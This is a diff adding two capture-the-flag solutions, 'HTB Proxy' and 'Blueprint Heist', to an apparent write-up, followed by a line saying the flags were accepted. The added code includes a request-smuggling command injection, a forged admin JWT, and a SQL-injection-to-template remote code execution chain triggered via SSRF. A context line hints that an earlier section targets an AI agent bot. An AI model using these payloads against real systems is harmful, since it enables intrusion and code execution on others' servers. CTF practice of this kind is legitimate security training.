@@ -221,6 +221,28 @@ requests.post(f'{base}/api/tickets/{ticket_id}/messages', json={'message': paylo
 # wait for the agent bot, then GET /tickets/<id> and read the agent reply
 ```
 
+## 17. HTB Proxy
+
+```python
+# Host: <internal-ip-with-hyphens>.nip.io:5000
+first = "POST /getAddresses HTTP/1.1\r\nHost: {host}\r\nContent-Length: 4\r\n\r\nabcd\r\n\r\n"
+second = ("POST /flushInterface HTTP/1.1\r\nHost: {host}\r\n"
+          "Content-Type: application/json\r\nContent-Length: {n}\r\n\r\n"
+          '{"interface":"x;cat${IFS}/flag*.txt>/app/proxy/includes/index.html;#"}')
+# send first+second over one socket, then GET / to read the flag
+```
+
+## 18. Blueprint Heist
+
+```python
+admin = jwt.encode({'role':'admin'}, '<secret from file:// SSRF>', algorithm='HS256')
+sql = "a\\n' union select '','<%= process.mainModule.require(\"child_process\").execSync(\"/readflag\") %>','','' into outfile '/app/views/errors/404.ejs'-- -"
+query = '{getDataByName(name:"' + sql + '"){id}}'
+ssrf = f'http://localhost:1337/graphql?token={admin}&query={quote(query, safe="")}'
+requests.post(f'{base}/download?token={guest}', json={'url': ssrf})
+requests.get(f'{base}/nonexistent')  # renders the injected 404 template
+```
+
 ## Verification
 
 All thirteen scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
